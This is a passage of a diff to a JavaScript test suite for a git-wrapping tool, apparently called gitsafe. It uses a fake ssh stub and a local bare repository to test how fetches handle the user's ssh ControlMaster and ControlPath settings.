+cp=\${cp/#\\~/$HOME}; cp=\${cp//%h/$host}; cp=\${cp//%p/22}; cp=\${cp//%r/git}
+if [ -n "$cp" ] && [ -S "$cp" ]; then
+  ( cd "\${cp%/*}" && ${JSON.stringify(path.join(REAL_EXEC, 'git-credential-cache'))} --socket "./\${cp##*/}" exit ) >/dev/null 2>&1
+elif [ -n "$cp" ] && { [ "$cm" = auto ] || [ "$cm" = yes ]; }; then
+  ( : > "$cp" ) 2>/dev/null || { echo "unix_listener: cannot bind to path $cp: Operation not permitted" >&2; exit 255; }
+  rm -f "$cp"
+fi
+unset GIT_DIR GIT_WORK_TREE GIT_COMMON_DIR GIT_OBJECT_DIRECTORY GIT_INDEX_FILE
+exec /bin/sh -c "PATH=${REAL_EXEC}:\\$PATH; $cmd"
+`, { mode: 0o755 })
+  const H = path.join(U, 'cm-home')
+  fs.rmSync(H, { recursive: true, force: true })
+  fs.mkdirSync(path.join(H, '.ssh'), { recursive: true })
+  const P = repo(path.join(U, 'cm-proj'), { attributes: false })
+  // (The "remote" in the repository's own git folder, which a fetch may read.)
+  const remote = path.join(P, '.git', 'remote.git')
+  gitIn(P, 'init', '-q', '--bare', remote)
+  gitIn(P, 'push', '-q', remote, 'main:refs/heads/from-ssh')
+  gitIn(P, 'remote', 'add', 'origin', `ssh://git@fakehost${slash(remote)}`)
+  const fetched = () => spawnSync('git', ['-C', P, 'rev-parse', '-q', '--verify', 'refs/remotes/origin/from-ssh'], { encoding: 'utf8' }).status === 0
+  const said = () => (fs.existsSync(path.join(P, '.git', 'ssh-args')) ? fs.readFileSync(path.join(P, '.git', 'ssh-args'), 'utf8') : '')
+  const fresh = () => { fs.rmSync(path.join(P, '.git', 'ssh-args'), { force: true }); spawnSync('git', ['-C', P, 'update-ref', '-d', 'refs/remotes/origin/from-ssh']) }
+  const had = fs.readFileSync(process.env.GIT_CONFIG_GLOBAL, 'utf8')
+  try {
+    // A ControlPath no pattern can say (in your home itself), ControlMaster auto: your own ssh command.
+    write(path.join(H, '.ssh', 'config'), 'Host *\n  ControlMaster auto\n  ControlPath ~/.ssh_mux_%h_%p_%r\n')
+    fs.writeFileSync(process.env.GIT_CONFIG_GLOBAL, `${had}[core]\n\tsshCommand = ${path.join(B, 'ssh')}\n`)
+    fresh()
+    const a = await withEnv({ HOME: H }, () => gitsafe.git(P, ['fetch', '--quiet', '--end-of-options', 'origin'], { net: true, timeout: 30000 }))
+    ok(a.ok && fetched() && /-o ControlMaster=no/.test(said()), 'a ControlPath it can\'t allow, your own ssh command: the fetch goes through, with ControlMaster=no', { a, said: said() })
+    // The same with no ssh command of yours: ssh as PATH finds it.
+    fs.writeFileSync(process.env.GIT_CONFIG_GLOBAL, had)
+    fresh()
+    const b = await withEnv({ HOME: H, PATH: `${B}${path.delimiter}${process.env.PATH}` }, () => gitsafe.git(P, ['fetch', '--quiet', '--end-of-options', 'origin'], { net: true, timeout: 30000 }))
+    ok(b.ok && fetched() && /-o ControlMaster=no/.test(said()), 'and with none: ssh as PATH finds it, the same', { b, said: said() })
+    // A connection you have open already (its socket where your ControlPath says): used.
+    write(path.join(H, '.ssh', 'config'), 'Host *\n  ControlMaster auto\n  ControlPath ~/.ssh/cm-%h\n')
+    const { createServer } = await import('node:net')
+    const master = { n: 0 }
+    master.server = createServer((c) => { master.n++; c.destroy() })
+    const was = process.cwd()
+    process.chdir(path.join(H, '.ssh'))
+    try { master.server.listen('cm-fakehost') } finally { process.chdir(was) }
+    await new Promise((res) => master.server.once('listening', res))
+    fresh()
+    const c = await withEnv({ HOME: H, PATH: `${B}${path.delimiter}${process.env.PATH}` }, () => gitsafe.git(P, ['fetch', '--quiet', '--end-of-options', 'origin'], { net: true, timeout: 30000 }))
+    master.server.close()
+    ok(c.ok && fetched() && master.n > 0, 'a connection you have open (its socket there): ssh still reaches it', { c, conns: master.n, said: said() })
+  } finally {
+    fs.writeFileSync(process.env.GIT_CONFIG_GLOBAL, had)
+  }
 })
 
 await part('a worktrees folder that\'s a link to another folder of yours (worktree prune)', async () => {
